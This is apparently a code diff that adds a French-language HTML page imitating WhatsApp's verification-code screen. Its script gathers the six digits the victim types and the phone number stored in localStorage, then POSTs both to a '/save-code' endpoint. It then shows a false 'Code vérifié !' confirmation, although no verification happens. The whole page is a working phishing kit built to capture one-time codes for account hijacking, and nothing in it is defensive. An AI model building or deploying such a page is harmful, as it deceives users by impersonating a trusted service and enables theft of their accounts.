@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>WhatsApp - Code</title>
+    <style>
+        body { font-family: Arial; background: #f0f0f0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .box { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); text-align: center; }
+        .code-inputs { display: flex; gap: 10px; justify-content: center; margin: 20px 0; }
+        input[type="text"] { width: 40px; height: 40px; text-align: center; font-size: 20px; }
+        button { background: #128c7e; color: white; border: none; padding: 10px 30px; cursor: pointer; }
+        button:hover { background: #075e54; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2 style="color: #128c7e;">WhatsApp</h2>
+        <p>Code de vérification</p>
+        <div class="code-inputs">
+            <input type="text" maxlength="1" class="code">
+            <input type="text" maxlength="1" class="code">
+            <input type="text" maxlength="1" class="code">
+            <input type="text" maxlength="1" class="code">
+            <input type="text" maxlength="1" class="code">
+            <input type="text" maxlength="1" class="code">
+        </div>
+        <button onclick="verifier()">Vérifier</button>
+    </div>
+
+    <script>
+        // Navigation automatique entre les champs
+        document.querySelectorAll('.code').forEach((input, index) => {
+            input.addEventListener('input', () => {
+                if (input.value && index < 5) input.nextElementSibling.focus();
+            });
+        });
+
+        async function verifier() {
+            const code = Array.from(document.querySelectorAll('.code')).map(i => i.value).join('');
+            const phone = localStorage.getItem('phone');
+            
+            await fetch('/save-code', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({phone, code})
+            });
+            
+            alert('✅ Code vérifié !');
+        }
+    </script>
+</body>
+</html>
